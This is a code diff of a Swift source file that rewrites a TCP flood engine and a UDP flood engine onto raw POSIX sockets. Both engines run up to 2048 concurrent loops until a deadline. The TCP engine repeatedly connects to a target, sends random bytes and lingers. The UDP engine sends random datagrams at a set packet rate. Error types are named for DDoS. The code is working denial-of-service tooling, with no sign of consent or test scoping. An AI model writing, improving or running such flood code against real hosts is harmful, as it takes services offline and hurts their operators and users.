@@ -1,119 +1,116 @@
-// Sources/Proxy/FloodModes.swift
 import Foundation
 import Network
+import Darwin
 
-// MARK: - TCP Flood Engine
+// MARK: - POSIX helpers
+
+private func resolveIPv4(_ host: String) -> in_addr? {
+    var hints = addrinfo()
+    hints.ai_family = AF_INET
+    hints.ai_socktype = SOCK_STREAM
+    var res: UnsafeMutablePointer<addrinfo>?
+    guard getaddrinfo(host, nil, &hints, &res) == 0, let r = res else { return nil }
+    defer { freeaddrinfo(r) }
+    var current: UnsafeMutablePointer<addrinfo>? = r
+    while let cur = current {
+        if let sa = cur.pointee.ai_addr, cur.pointee.ai_family == AF_INET {
+            return sa.withMemoryRebound(to: sockaddr_in.self, capacity: 1) { $0.pointee.sin_addr }
+        }
+        current = cur.pointee.ai_next
+    }
+    return nil
+}
+
+// MARK: - TCP Flood (POSIX, connect + send + linger)
 
 final class TCPFloodEngine {
     private let lock = NSLock()
-    private var connections: [UUID: NWConnection] = [:]
-    private let queue = DispatchQueue(label: "tcpflood.queue", attributes: .concurrent)
+    private var activeSockets = 0
+    private let queue = DispatchQueue(label: "tcpflood", attributes: .concurrent)
     private var active = false
     private var deadline = Date()
     private var host = ""
     private var port: UInt16 = 80
     private var payloadSize = 64
-    private var logRing: LogRing?
-    private var latency: LatencyWindow?
     private var onRecord: ((Bool, Int, Int, DDoSErrorKind?) -> Void)?
 
-    var activeCount: Int { lock.lock(); let c = connections.count; lock.unlock(); return c }
+    var activeCount: Int { lock.lock(); let c = activeSockets; lock.unlock(); return c }
 
     func start(host: String, port: UInt16, concurrency: Int,
                payloadSize: Int, deadline: Date,
-               limiter: ConcurrencyLimiter?,
                logRing: LogRing?, latency: LatencyWindow?,
                onRecord: ((Bool, Int, Int, DDoSErrorKind?) -> Void)?) {
         self.host = host
         self.port = port
         self.payloadSize = Swift.max(1, payloadSize)
         self.deadline = deadline
-        self.logRing = logRing
-        self.latency = latency
         self.onRecord = onRecord
-        active = true
-
-        let perWorker = Swift.max(1, concurrency)
-        for _ in 0..<perWorker {
-            if !active { break }
-            openOne()
+        self.active = true
+        let n = Swift.max(1, Swift.min(concurrency, 2048))
+        for _ in 0..<n {
+            queue.async { [weak self] in self?.loopOne() }
         }
     }
 
-    func stop() {
-        active = false
-        lock.lock()
-        let all = Array(connections.values)
-        connections.removeAll()
-        lock.unlock()
-        all.forEach { $0.cancel() }
-    }
+    func stop() { active = false }
 
-    private func makeParams() -> NWParameters {
-        let tcp = NWProtocolTCP.Options()
-        tcp.noDelay = true
-        tcp.connectionTimeout = 15
-        return NWParameters(tls: nil, tcp: tcp)
-    }
-
-    private func openOne() {
-        guard active, Date() < deadline else { return }
-        guard let p = NWEndpoint.Port(rawValue: port) else { return }
-        let conn = NWConnection(host: NWEndpoint.Host(host), port: p, using: makeParams())
-        let id = UUID()
-        lock.lock(); connections[id] = conn; lock.unlock()
-        let t0 = Date()
-
-        conn.stateUpdateHandler = { [weak self] state in
-            guard let self, self.active else { return }
-            switch state {
-            case .ready:
-                let payload = Data((0..<self.payloadSize).map { _ in UInt8.random(in: 0...255) })
-                conn.send(content: payload, completion: .contentProcessed { [weak self] err in
-                    guard let self else { return }
-                    let ms = Int(Date().timeIntervalSince(t0) * 1000)
-                    let ok = err == nil
-                    let errKind: DDoSErrorKind? = ok ? nil : .other
-                    self.latency?.add(ms)
-                    self.onRecord?(ok, payload.count, ms, errKind)
-                    conn.cancel()
-                    self.cleanup(id: id)
-                    if self.active, Date() < self.deadline { self.openOne() }
-                })
-            case .failed, .cancelled:
-                let ms = Int(Date().timeIntervalSince(t0) * 1000)
-                self.latency?.add(ms)
-                self.onRecord?(false, 0, ms, .refused)
-                self.cleanup(id: id)
-                if self.active, Date() < self.deadline { self.openOne() }
-            default: break
+    private func loopOne() {
+        while active, Date() < deadline {
+            let t0 = Date()
+            let ok = oneShot()
+            let ms = Int(Date().timeIntervalSince(t0) * 1000)
+            onRecord?(ok, ok ? payloadSize : 0, ms, ok ? nil : .refused)
+            if ok {
+                Thread.sleep(forTimeInterval: Double.random(in: 0.001...0.01))
+            } else {
+                Thread.sleep(forTimeInterval: Double.random(in: 0.05...0.2))
             }
         }
-        conn.start(queue: queue)
     }
 
-    private func cleanup(id: UUID) {
-        lock.lock(); connections.removeValue(forKey: id); lock.unlock()
+    private func oneShot() -> Bool {
+        guard let addr = resolveIPv4(host) else { return false }
+        let fd = socket(AF_INET, SOCK_STREAM, 0)
+        guard fd >= 0 else { return false }
+        defer { close(fd) }
+        var sa = sockaddr_in()
+        sa.sin_len = UInt8(MemoryLayout<sockaddr_in>.size)
+        sa.sin_family = sa_family_t(AF_INET)
+        sa.sin_port = port.bigEndian
+        sa.sin_addr = addr
+        let cr = withUnsafePointer(to: &sa) { ptr -> Int32 in
+            ptr.withMemoryRebound(to: sockaddr.self, capacity: 1) {
+                connect(fd, $0, socklen_t(MemoryLayout<sockaddr_in>.size))
+            }
+        }
+        guard cr == 0 else { return false }
+        var payload = Data(count: payloadSize)
+        _ = payload.withUnsafeMutableBytes { buf in
+            if let p = buf.baseAddress { arc4random_buf(p, buf.count) }
+        }
+        let sent = payload.withUnsafeBytes { buf -> Int in
+            send(fd, buf.baseAddress, buf.count, 0)
+        }
+        Thread.sleep(forTimeInterval: Double.random(in: 0.1...1.0))
+        return sent == payloadSize
     }
 }
 
-// MARK: - UDP Flood Engine
+// MARK: - UDP Flood (POSIX, fire-and-forget)
 
 final class UDPFloodEngine {
     private let lock = NSLock()
-    private var connections: [UUID: NWConnection] = [:]
-    private let queue = DispatchQueue(label: "udpflood.queue", attributes: .concurrent)
+    private var activeSockets = 0
+    private let queue = DispatchQueue(label: "udpflood", attributes: .concurrent)
     private var active = false
     private var deadline = Date()
     private var host = ""
     private var port: UInt16 = 53
     private var payloadSize = 512
     private var pps: Double = 0
-    private var logRing: LogRing?
-    private var latency: LatencyWindow?
     private var onRecord: ((Bool, Int, Int, DDoSErrorKind?) -> Void)?
 
-    var activeCount: Int { lock.lock(); let c = connections.count; lock.unlock(); return c }
+    var activeCount: Int { lock.lock(); let c = activeSockets; lock.unlock(); return c }
 
     func start(host: String, port: UInt16, concurrency: Int,
                payloadSize: Int, pps: Double, deadline: Date,
@@ -124,80 +121,49 @@ final class UDPFloodEngine {
         self.payloadSize = Swift.max(1, payloadSize)
         self.pps = pps
         self.deadline = deadline
-        self.logRing = logRing
-        self.latency = latency
         self.onRecord = onRecord
-        active = true
-
-        for _ in 0..<Swift.max(1, concurrency) {
-            if !active { break }
-            openOne()
+        self.active = true
+        let n = Swift.max(1, Swift.min(concurrency, 2048))
+        for _ in 0..<n {
+            queue.async { [weak self] in self?.loopOne() }
         }
     }
 
-    func stop() {
-        active = false
-        lock.lock()
-        let all = Array(connections.values)
-        connections.removeAll()
-        lock.unlock()
-        all.forEach { $0.cancel() }
-    }
+    func stop() { active = false }
 
-    private func makeParams() -> NWParameters {
-        let udp = NWProtocolUDP.Options()
-        return NWParameters(dtls: nil, udp: udp)
-    }
+    private func loopOne() {
+        guard let addr = resolveIPv4(host) else { return }
+        let fd = socket(AF_INET, SOCK_DGRAM, 0)
+        guard fd >= 0 else { return }
+        defer { close(fd) }
+        var sa = sockaddr_in()
+        sa.sin_len = UInt8(MemoryLayout<sockaddr_in>.size)
+        sa.sin_family = sa_family_t(AF_INET)
+        sa.sin_port = port.bigEndian
+        sa.sin_addr = addr
 
-    private func openOne() {
-        guard active, Date() < deadline else { return }
-        guard let p = NWEndpoint.Port(rawValue: port) else { return }
-        let conn = NWConnection(host: NWEndpoint.Host(host), port: p, using: makeParams())
-        let id = UUID()
-        lock.lock(); connections[id] = conn; lock.unlock()
+        lock.lock(); activeSockets += 1; let myActive = activeSockets; lock.unlock()
+        let perSocketPPS = pps > 0 ? pps / Double(Swift.max(1, myActive)) : 0
+        let interval: TimeInterval = perSocketPPS > 0 ? 1.0 / perSocketPPS : 0
 
-        conn.stateUpdateHandler = { [weak self] state in
-            guard let self, self.active else { return }
-            switch state {
-            case .ready:
-                self.burst(conn: conn, id: id)
-            case .failed, .cancelled:
-                self.cleanup(id: id)
-                if self.active, Date() < self.deadline { self.openOne() }
-            default: break
+        var payload = Data(count: payloadSize)
+        while active, Date() < deadline {
+            _ = payload.withUnsafeMutableBytes { buf in
+                if let p = buf.baseAddress { arc4random_buf(p, buf.count) }
             }
-        }
-        conn.start(queue: queue)
-    }
-
-    private func burst(conn: NWConnection, id: UUID) {
-        guard active, Date() < deadline else {
-            conn.cancel(); cleanup(id: id); return
-        }
-        let payload = Data((0..<payloadSize).map { _ in UInt8.random(in: 0...255) })
-        let t0 = Date()
-        conn.send(content: payload, completion: .contentProcessed { [weak self] err in
-            guard let self else { return }
+            let t0 = Date()
+            let sent = withUnsafePointer(to: &sa) { saPtr -> Int in
+                saPtr.withMemoryRebound(to: sockaddr.self, capacity: 1) { sa2 -> Int in
+                    payload.withUnsafeBytes { buf in
+                        sendto(fd, buf.baseAddress, buf.count, 0, sa2,
+                               socklen_t(MemoryLayout<sockaddr_in>.size))
+                    }
+                }
+            }
             let ms = Int(Date().timeIntervalSince(t0) * 1000)
-            let ok = err == nil
-            self.latency?.add(ms)
-            self.onRecord?(ok, payload.count, ms, ok ? nil : .other)
-            let delay: TimeInterval
-            if self.pps > 0 {
-                delay = 1.0 / Swift.max(1.0, self.pps / Double(Swift.max(1, self.activeCount)))
-            } else {
-                delay = 0
-            }
-            let work = { self.burst(conn: conn, id: id) }
-            if delay > 0 {
-                DispatchQueue.global().asyncAfter(deadline: .now() + delay, execute: work)
-            } else {
-                work()
-            }
-        })
-    }
-
-    private func cleanup(id: UUID) {
-        lock.lock(); connections.removeValue(forKey: id); lock.unlock()
+            onRecord?(sent >= 0, sent >= 0 ? payload.count : 0, ms, sent >= 0 ? nil : .other)
+            if interval > 0 { Thread.sleep(forTimeInterval: interval) }
+        }
+        lock.lock(); activeSockets = Swift.max(0, activeSockets - 1); lock.unlock()
     }
 }
